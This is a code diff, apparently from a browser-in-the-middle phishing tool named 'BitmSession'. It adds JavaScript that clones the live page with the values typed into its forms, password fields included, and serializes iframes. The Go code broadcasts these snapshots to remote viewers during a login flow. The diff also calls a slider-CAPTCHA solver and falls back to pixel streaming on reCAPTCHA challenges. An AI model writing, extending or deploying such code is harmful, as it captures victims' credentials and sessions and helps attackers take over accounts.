+		if(!root) return "0";
+		var c=root.cloneNode(true);
+		var srcs=document.querySelectorAll("input,textarea,select");
+		var dsts=c.querySelectorAll("input,textarea,select");
+		for(var i=0;i<srcs.length;i++){
+			var s=srcs[i], d=dsts[i];
+			if(!d) continue;
+			var tag=s.tagName;
+			if(tag==="INPUT"){
+				var tp=(s.type||"text").toLowerCase();
+				if(tp==="checkbox"||tp==="radio"){ if(s.checked) d.setAttribute("checked",""); else d.removeAttribute("checked"); }
+				else if(tp!=="file"){ d.setAttribute("value", s.value||""); }
+			} else if(tag==="TEXTAREA"){
+				d.textContent=s.value||"";
+			} else if(tag==="SELECT"){
+				for(var j=0;j<s.options.length && j<d.options.length;j++){
+					if(s.options[j] && s.options[j].selected) d.options[j].setAttribute("selected","");
+					else if(d.options[j]) d.options[j].removeAttribute("selected");
+				}
+			}
+		}
+		var sheets={};
+		for(var si=0;si<document.styleSheets.length;si++){
+			var sh=document.styleSheets[si];
+			try{
+				var txt="", rr=sh.cssRules||[];
+				for(var ri=0;ri<rr.length;ri++){ txt+=rr[ri].cssText+"\n"; }
+				if(txt && sh.href){ sheets[sh.href]=txt; }
+			}catch(e){}
+		}
+		var links=c.querySelectorAll('link[rel~="stylesheet"]');
+		for(var li=0;li<links.length;li++){
+			var lk=links[li], href=lk.getAttribute("href")||"";
+			var abs=href;
+			try{ abs=new URL(href, location.href).href; }catch(e){}
+			var css=sheets[abs]||sheets[href];
+			if(css){
+				var st=document.createElement("style");
+				st.textContent=css;
+				lk.parentNode.replaceChild(st, lk);
+			}
+		}
+		var junk=c.querySelectorAll('script, link[as=script], link[rel=modulepreload], meta[http-equiv], base');
+		for(var jx=0;jx<junk.length;jx++){ if(junk[jx].parentNode) junk[jx].parentNode.removeChild(junk[jx]); }
+		var all=c.querySelectorAll("*");
+		for(var ai=0;ai<all.length;ai++){
+			var el=all[ai], attrs=el.attributes;
+			for(var k=attrs.length-1;k>=0;k--){
+				var an=attrs[k].name||"";
+				if(an.length>2 && an.slice(0,2).toLowerCase()==="on"){ el.removeAttribute(an); }
+			}
+		}
+		var tg=c.querySelectorAll("[target]");
+		for(var ti=0;ti<tg.length;ti++){ tg[ti].removeAttribute("target"); }
+		return JSON.stringify({u:location.href||"", t:document.title||"", h:c.outerHTML});
+	}catch(e){ return "0"; }
+})()`
+
+// collectChildFrames serializes visible child iframes into inert HTML the
+// viewer can mount as same-origin srcdoc frames. It also returns a combined
+// signature so a change inside a frame triggers a new snapshot.
+func (b *BitmSession) collectChildFrames() ([]bitmMirrorFrame, string) {
+	infos := b.frameInfos()
+	if len(infos) == 0 {
+		return nil, ""
+	}
+	h := sha256.New()
+	frames := make([]bitmMirrorFrame, 0, len(infos))
+	for _, info := range infos {
+		if info.W < 16 || info.H < 16 {
+			continue
+		}
+		if info.OX+info.W <= 0 || info.OY+info.H <= 0 {
+			continue
+		}
+		v, err := b.evalFrame(info.FrameID, bitmChildSnapJS, false)
+		if err != nil || v == "" || v == "0" {
+			continue
+		}
+		var out struct {
+			U string `json:"u"`
+			T string `json:"t"`
+			H string `json:"h"`
+		}
+		if json.Unmarshal([]byte(v), &out) != nil || strings.TrimSpace(out.H) == "" {
+			continue
+		}
+		u := out.U
+		if u == "" {
+			u = info.URL
+		}
+		html := bitmMirrorHTML(out.H, u)
+		sum := sha256.Sum256([]byte(html))
+		key := fmt.Sprintf("%x", sum[:8])
+		frames = append(frames, bitmMirrorFrame{Index: info.IframeIndex, URL: u, HTML: html, Key: key, Sig: key})
+		fmt.Fprintf(h, "%d|%s|%s|", info.IframeIndex, u, key)
+	}
+	if len(frames) == 0 {
+		return nil, ""
+	}
+	sum := h.Sum(nil)
+	return frames, fmt.Sprintf("%x", sum[:8])
+}
+
 // pushSnapshot captures the live DOM and hands it to the viewers. It is also
 // the step boundary: a new URL means the login moved on.
 func (b *BitmSession) pushSnapshot() {
@@ -1946,7 +2494,9 @@ func (b *BitmSession) pushSnapshot() {
 		b.snapMu.Unlock()
 		return
 	}
-	sig := fmt.Sprintf("%s|%d|%d|%d|%d", metaOut.U, metaOut.N, metaOut.E, metaOut.F, metaOut.L)
+	go b.maybeSolveSlider()
+	frames, childSig := b.collectChildFrames()
+	sig := fmt.Sprintf("%s|%d|%d|%d|%d|%s", metaOut.U, metaOut.N, metaOut.E, metaOut.F, metaOut.L, childSig)
 	if !b.httpMode && strings.Contains(metaOut.U, "/challenge/recaptcha") {
 		b.startCast()
 	} else {
@@ -1991,13 +2541,13 @@ func (b *BitmSession) pushSnapshot() {
 	html := b.inlineStyles(bitmMirrorHTML(out.HTML, metaOut.U), metaOut.U)
 	log.Debug("bitm: snap raw=%d out=%d styles=%d", len(out.HTML), len(html), strings.Count(out.HTML, "<style"))
 	b.snapMu.Lock()
-	b.snap, b.lastURL, b.lastText, b.lastSig = html, metaOut.U, metaOut.X, sig
+	b.snap, b.frames, b.lastURL, b.lastText, b.lastSig = html, frames, metaOut.U, metaOut.X, sig
 	b.seq++
 	b.snapMu.Unlock()
 	b.mgr.pvMu.Lock()
-	b.mgr.preview[b.pl.Name] = bitmPreview{HTML: html, URL: metaOut.U}
+	b.mgr.preview[b.pl.Name] = bitmPreview{HTML: html, URL: metaOut.U, Frames: frames}
 	b.mgr.pvMu.Unlock()
-	b.broadcast(map[string]any{"t": "page", "u": metaOut.U, "h": html})
+	b.broadcast(map[string]any{"t": "page", "u": metaOut.U, "h": html, "frames": frames})
 }
 
 // startCast falls back to pixel streaming for the current page. It is used when
